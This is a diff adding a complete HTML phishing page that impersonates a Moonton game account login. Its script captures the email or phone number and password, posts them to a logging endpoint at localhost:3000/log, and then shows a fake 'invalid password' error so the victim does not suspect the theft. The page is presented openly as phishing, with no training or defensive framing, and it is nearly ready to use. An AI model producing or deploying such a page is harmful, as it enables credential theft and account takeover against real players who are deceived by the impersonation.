@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Moonton Account Login</title>
+    <style>
+      body {
+        font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+        background-color: #f0f2f5;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        margin: 0;
+        color: #333;
+      }
+      #phishForm {
+        background: white;
+        padding: 25px;
+        border-radius: 10px;
+        box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        width: 350px;
+        text-align: center;
+      }
+      .logo {
+        margin-bottom: 20px;
+      }
+      .logo img {
+        width: 150px;
+      }
+      .form-group {
+        position: relative;
+        margin-bottom: 20px;
+      }
+      .form-group input {
+        width: 100%;
+        padding: 12px 15px;
+        border: 1px solid #ddd;
+        border-radius: 5px;
+        font-size: 14px;
+        outline: none;
+        transition: border 0.3s;
+      }
+      .form-group input:focus {
+        border-color: #007bff;
+      }
+      .form-group label {
+        position: absolute;
+        top: -10px;
+        left: 10px;
+        background: white;
+        padding: 0 5px;
+        font-size: 12px;
+        color: #777;
+      }
+      .password-toggle {
+        position: absolute;
+        right: 10px;
+        top: 12px;
+        cursor: pointer;
+      }
+      .password-toggle img {
+        width: 20px;
+        height: 20px;
+        opacity: 0.6;
+      }
+      .error-message {
+        color: #ff4d4f;
+        font-size: 12px;
+        margin-top: -15px;
+        margin-bottom: 10px;
+        display: none;
+      }
+      button {
+        width: 100%;
+        padding: 12px;
+        background-color: #007bff;
+        color: white;
+        border: none;
+        border-radius: 5px;
+        font-size: 16px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: background 0.3s;
+      }
+      button:hover {
+        background-color: #0056b3;
+      }
+      .signup-link {
+        margin-top: 15px;
+        font-size: 14px;
+        color: #666;
+      }
+      .signup-link a {
+        color: #007bff;
+        text-decoration: none;
+      }
+      .signup-link a:hover {
+        text-decoration: underline;
+      }
+    </style>
+  </head>
+  <body>
+    <form id="phishForm">
+      <div class="logo">
+        <!-- Fake Moonton logo (replace with a placeholder if needed) -->
+        <img src="https://i.ibb.co/0jQ7ZJN/moonton-logo.png" alt="Moonton" />
+      </div>
+      <div class="form-group">
+        <input type="text" name="email" id="email" placeholder=" " required />
+        <label>Email or Phone Number</label>
+      </div>
+      <div class="form-group">
+        <input
+          type="password"
+          name="password"
+          id="password"
+          placeholder=" "
+          required
+        />
+        <label>Password</label>
+        <div class="password-toggle" onclick="togglePassword()">
+          <img
+            src="https://i.ibb.co/PYpHF6b/moonton-Show-Password.png"
+            id="toggleIcon"
+          />
+        </div>
+      </div>
+      <div class="error-message" id="errorMessage">
+        Invalid email or password. Please try again.
+      </div>
+      <button type="submit">Log In</button>
+      <div class="signup-link">
+        Don't have an account? <a href="#">Sign Up</a>
+      </div>
+    </form>
+    <script>
+      // Toggle password visibility
+      function togglePassword() {
+        const passwordField = document.getElementById("password");
+        const toggleIcon = document.getElementById("toggleIcon");
+        if (passwordField.type === "password") {
+          passwordField.type = "text";
+          toggleIcon.src = "https://i.ibb.co/pZDr8sd/moonton-Hide-Password.png";
+        } else {
+          passwordField.type = "password";
+          toggleIcon.src = "https://i.ibb.co/PYpHF6b/moonton-Show-Password.png";
+        }
+      }
+
+      // Form submission (sends data to local server)
+      document
+        .getElementById("phishForm")
+        .addEventListener("submit", async (e) => {
+          e.preventDefault();
+          const formData = new FormData(e.target);
+          const data = Object.fromEntries(formData.entries());
+
+          try {
+            const response = await fetch("http://localhost:3000/log", {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify(data),
+            });
+            // Show fake error message (like real phishing pages do)
+            document.getElementById("errorMessage").style.display = "block";
+          } catch (err) {
+            console.error("Error:", err);
+          }
+        });
+    </script>
+  </body>
+</html>
